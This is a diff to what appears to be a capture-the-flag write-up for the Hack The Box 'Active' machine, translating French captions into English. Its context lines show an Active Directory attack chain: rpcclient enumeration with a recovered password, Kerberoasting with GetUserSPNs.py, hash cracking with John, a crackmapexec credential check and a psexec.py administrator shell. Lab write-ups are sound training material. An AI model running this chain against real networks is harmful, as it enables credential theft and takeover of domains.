@@ -192,7 +192,7 @@ rpcclient -U "SVC_TGS%GPPstillStandingStrong2k18" 10.10.10.100
 
 <figure><img src="../../../.gitbook/assets/image (2095).png" alt=""><figcaption></figcaption></figure>
 
-#### - Pour identifier les membres du groupe admin :
+#### - To identify the admin group members:
 
 ```bash
 rpcclient -U "SVC_TGS%GPPstillStandingStrong2k18" 10.10.10.100 -c 'querygroupmem 0x200'
@@ -236,7 +236,7 @@ GetUserSPNs.py active.htb/SVC_TGS:GPPstillStandingStrong2k18 -request
 
 ### **Cracking des Hashes:**
 
-Utiliser John pour tenter de cracker les hashes obtenus
+Use John to try cracking the obtained hashes.
 
 ```bash
 john --wordlist=/usr/share/wordlists/rockyou.txt hash
@@ -256,7 +256,7 @@ crackmapexec smb 10.10.10.100 -u 'Administrator' -p 'Ticketmaster1968'
 
 ### **Psexec execution:**
 
-Utiliser psexec.py pour obtenir un shell interactif en tant qu'administrateur.
+Use psexec.py to obtain an interactive shell as administrator.
 
 ```bash
 psexec.py active.htb/Administrator:Ticketmaster1968@10.10.10.100 cmd.exe
